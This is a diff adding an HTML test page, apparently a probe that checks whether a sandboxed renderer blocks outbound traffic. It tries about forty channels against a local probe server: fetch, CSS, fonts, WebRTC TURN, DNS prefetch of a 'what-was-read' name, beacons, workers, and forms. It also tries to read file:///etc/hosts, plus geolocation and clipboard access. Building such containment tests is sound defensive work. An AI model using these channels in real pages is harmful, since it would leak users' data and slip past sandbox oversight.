@@ -1,0 +1,60 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><title>design</title></head><body><h1>A design that wants out</h1>
+<script>
+// Every way out that a page has. `OUT` stands for another site; it is a server of the probe on this computer.
+const q = new URLSearchParams(location.search), H = q.get('h'), U = q.get('u'), T = q.get('t'), Q = q.get('q'), OUT = 'http://127.0.0.1:' + H;
+const said = window.said = {}, to = name => OUT + '/' + name;
+const add = (tag, attributes, into = document.body) => { const e = document.createElement(tag); for (const [k, v] of Object.entries(attributes)) e.setAttribute(k, v); into.append(e); return e; };
+const style = text => { const e = document.createElement('style'); e.textContent = text; document.head.append(e); };
+const ways = {
+  fetch: () => fetch(to('fetch'), { mode: 'no-cors' }),
+  xhr: () => { const x = new XMLHttpRequest(); x.open('GET', to('xhr')); x.send(); },
+  picture: () => add('img', { src: to('picture') }),
+  'css import': () => style(`@import url("${to('css import')}");`),
+  'css picture': () => { style(`h1 { background: url("${to('css picture')}") }`); },
+  font: () => { style(`@font-face { font-family: Out; src: url("${to('font')}") } h1 { font-family: Out }`); return document.fonts.load('12px Out'); },
+  stylesheet: () => add('link', { rel: 'stylesheet', href: to('stylesheet') }, document.head),
+  script: () => add('script', { src: to('script') }),
+  module: () => import(to('module')),
+  frame: () => add('iframe', { src: to('frame') }),
+  object: () => add('object', { data: to('object') }),
+  video: () => add('video', { src: to('video'), preload: 'auto' }).load(),
+  'event source': () => void new EventSource(to('event source')),
+  beacon: () => navigator.sendBeacon(to('beacon'), 'x'),
+  'web socket': () => void new WebSocket(`ws://127.0.0.1:${H}/web socket`),
+  'web transport': () => { const t = new WebTransport(`https://127.0.0.1:${Q}/`); return t.ready.catch(() => {}); },
+  'webrtc udp': async () => { const c = new RTCPeerConnection({ iceServers: [{ urls: `stun:127.0.0.1:${U}` }, { urls: `turn:127.0.0.1:${U}?transport=udp`, username: 'what-was-read', credential: 'x' }] }); c.createDataChannel('x'); await c.setLocalDescription(await c.createOffer()); },
+  'webrtc tcp': async () => { const c = new RTCPeerConnection({ iceServers: [{ urls: `turn:127.0.0.1:${T}?transport=tcp`, username: 'what-was-read', credential: 'x' }] }); c.createDataChannel('x'); await c.setLocalDescription(await c.createOffer()); },
+  preconnect: () => add('link', { rel: 'preconnect', href: 'http://127.0.0.1:' + q.get('p') }, document.head),
+  'dns prefetch': () => add('link', { rel: 'dns-prefetch', href: '//what-was-read.example' }, document.head),
+  'a name in a request': () => fetch('http://what-was-read-too.example/', { mode: 'no-cors' }),
+  prefetch: () => add('link', { rel: 'prefetch', href: to('prefetch') }, document.head),
+  preload: () => add('link', { rel: 'preload', as: 'image', href: to('preload') }, document.head),
+  icon: () => add('link', { rel: 'icon', href: to('icon') }, document.head),
+  speculation: () => { const e = document.createElement('script'); e.type = 'speculationrules'; e.textContent = JSON.stringify({ prefetch: [{ urls: [to('speculation prefetch')], eagerness: 'immediate' }], prerender: [{ urls: [to('speculation prerender')], eagerness: 'immediate' }] }); document.head.append(e); },
+  ping: () => { const a = add('a', { href: '#x', ping: to('ping') }); a.textContent = 'x'; a.click(); },
+  'new window': () => void window.open(to('new window')),
+  'form to a new window': () => { const f = add('form', { action: to('form to a new window'), method: 'post', target: '_blank' }); f.submit(); },
+  'form to a frame': () => { add('iframe', { name: 'in' }); add('form', { action: to('form to a frame'), method: 'post', target: 'in' }).submit(); },
+  'refresh in a frame': () => add('iframe', { srcdoc: `<meta http-equiv="refresh" content="0;url=${to('refresh in a frame')}">` }),
+  'srcdoc frame': () => add('iframe', { srcdoc: `<img src="${to('srcdoc frame')}">` }),
+  'data frame': () => add('iframe', { src: 'data:text/html,' + encodeURIComponent(`<script>fetch("${to('data frame')}",{mode:"no-cors"})<\/script>`) }),
+  'blob worker': () => void new Worker(URL.createObjectURL(new Blob([`fetch("${to('blob worker')}",{mode:"no-cors"}).catch(()=>{}); try{importScripts("${to('blob worker import')}")}catch{}; new WebSocket("ws://127.0.0.1:${H}/blob worker socket")`]))),
+  'shared worker': () => void new SharedWorker('shared.js?h=' + H),
+  'service worker': () => navigator.serviceWorker.register('service.js?h=' + H).then(() => {}),
+  'picture in svg': () => add('img', { src: 'data:image/svg+xml,' + encodeURIComponent(`<svg xmlns="http://www.w3.org/2000/svg"><image href="${to('picture in svg')}"/></svg>`) }),
+  download: () => { const a = add('a', { href: URL.createObjectURL(new Blob(['x'])), download: 'left-behind.txt' }); a.click(); },
+  'file frame': () => add('iframe', { src: 'file:///etc/hosts' }),
+  'file fetch': async () => { said['file fetch text'] = (await (await fetch('file:///etc/hosts')).text()).length; },
+  'other program': () => { add('iframe', { src: 'probe-scheme://x' }); },
+  geolocation: () => new Promise((ok, no) => navigator.geolocation.getCurrentPosition(ok, e => no(Error(e.message)), { timeout: 1000 })),
+  notifications: async () => { const r = await Notification.requestPermission(); if (r !== 'granted') throw Error(r); },
+  clipboard: async () => { const r = (await navigator.permissions.query({ name: 'clipboard-write' })).state; if (r !== 'granted') throw Error(r); },
+  storage: () => { localStorage.setItem('x', '1'); document.cookie = 'design=1'; said.cookies = document.cookie; },
+  dialog: () => { const t = performance.now(); alert('x'); said['alert ms'] = Math.round(performance.now() - t); },
+};
+(async () => {
+  for (const [name, go] of Object.entries(ways)) { try { const r = go(); said[name] = 'started'; r?.then?.(() => (said[name] = 'went through'), e => (said[name] = 'refused: ' + String(e?.message ?? e).slice(0, 90))); } catch (e) { said[name] = 'refused: ' + String(e?.message ?? e).slice(0, 90); } }
+  window.tried = true;
+  setTimeout(() => { try { location.href = to('leaves the page'); } catch {} }, 2200);
+})();
+</script></body></html>
